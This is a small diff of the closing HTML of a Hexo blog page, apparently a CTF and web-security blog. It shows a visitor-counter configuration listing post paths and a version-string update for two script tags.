   <script>window.BLOG_COUNTER = {"api":"https://abacus.jasoncameron.dev","namespace":"zomnap-blog","site_pv_offset":2259,"site_uv_offset":1146,"page_pv_offset":0,"page_offsets":{"/2026/03/10/vn-ctf2026/":1,"/2026/03/14/auth-china/":2,"/2026/03/19/放开我的变量/":5,"/2026/04/05/xss/":8,"/2026/04/07/xxe/":6,"/2026/04/08/upload/":5,"/2026/04/10/js/":3,"/2026/04/11/include/":1,"/2026/04/14/rce/":9,"/2026/04/28/linux/":1,"/2026/05/30/misc-web/":2,"/2026/05/31/yuwangbei/":2,"/2026/06/01/0xgame2025/":4,"/2026/06/07/浙江警察学院第九届信息网络安全竞赛/":10,"/2026/06/10/xtctf2026/":16,"/2026/07/06/summary/":55,"/2026/07/13/uploads/":16,"/2026/08/23/summer2026/":29,"/2026/09/15/taco-1/":16,"/2026/09/27/msctf2026/":1,"/2026/11/16/myctf2026/":1}};</script>
-  <script src="/js/visitor-counter.js?v=mwj7sbzi"></script>
-  <script src="/js/footer.js?v=mwj7sbzi"></script>
+  <script src="/js/visitor-counter.js?v=mxlozd89"></script>
+  <script src="/js/footer.js?v=mxlozd89"></script>
   <script src="/js/corner-cat.js"></script>
   <!-- hexo injector body_end end --></body>
 </html>
